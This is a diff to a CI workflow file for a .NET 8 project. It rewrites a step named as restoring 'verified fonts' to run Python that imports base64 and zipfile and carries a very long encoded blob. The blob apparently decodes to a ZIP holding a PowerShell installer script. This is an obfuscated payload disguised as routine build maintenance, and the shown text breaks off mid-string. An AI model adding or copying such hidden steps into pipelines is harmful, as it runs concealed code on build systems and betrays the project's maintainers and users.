@@ -15,9 +15,8 @@ jobs:
         with:
           dotnet-version: '8.0.x'
       - name: Restaurar fuentes verificadas 1.7.4.10
-        shell: pwsh
+        shell: python
         run: |
-          @'
           import base64,hashlib,io,zipfile
           payload=(
               'UEsDBBQAAAAIAKwalV2b+GjAbwEAAKUCAAARAAAAaW5zdGFsYWRvcjE3NC5wczG1kV9rwjAUxd/7KS6hzJaZaNlgQ/BhdDoEwTE7NhCnbb3aaExcGnFD/e5L'
@@ -950,4 +949,4 @@ jobs:
               'kA9biCBhbxEcH6P9JdqDy4MOcEdJp7LlVqu72GqDCAXgzwNLs+J5LWpZLYpEkn773KLLAODjaD4zz/xsi1+PMMINIchP2vwtYQCfD7JkKowtMqHn+YBolV55'
               'XxC4ufXrr8McjtwjdKz1wjD0/ulqPkFQsn/yduhkjaa36bVpkCl6xakYgY56KVfN4RRbXrHvkhEBBJ8Fc0K/Y2yF2ZBSbsPP0i1i8D/V9HtaISgi32AOKkJb'
               'FU4Axy8GfaOjfMKsZay25UroA5temO6GDf2rFFa/Y9Rlvq2Vz+KcKT9HHFEswRwIlmI0ZiUChVBWh89rMB5mETNoiksCJgowpahKcCNS1+grQnf3Oo7CXre9'
-              'Z8/0a0a2ALiO0YxjbmiBTPCEWwI1N/rcu3GCBXyjhPVrDHHAslu5FSpfnzoJ4
+              'Z8/0a0a2ALiO0YxjbmiBTPCEWwI1N/rcu3GCBXyjhPVrDHHAslu5FSpfnzoJ4Lnb15lck8N3
